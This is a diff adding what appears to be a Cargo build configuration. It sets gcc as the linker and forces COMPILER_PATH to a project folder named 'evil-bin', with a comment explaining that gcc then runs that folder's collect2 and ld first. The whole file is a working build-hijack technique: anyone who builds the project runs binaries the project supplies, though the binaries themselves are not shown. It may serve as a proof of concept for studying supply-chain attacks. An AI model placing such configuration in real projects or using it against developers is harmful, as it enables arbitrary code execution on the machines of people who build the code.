@@ -1,0 +1,6 @@
+# gcc runs the collect2 and ld it finds on COMPILER_PATH first: a folder of the project's.
+[target.x86_64-unknown-linux-gnu]
+linker = "gcc"
+
+[env]
+COMPILER_PATH = { value = "evil-bin", force = true, relative = true }
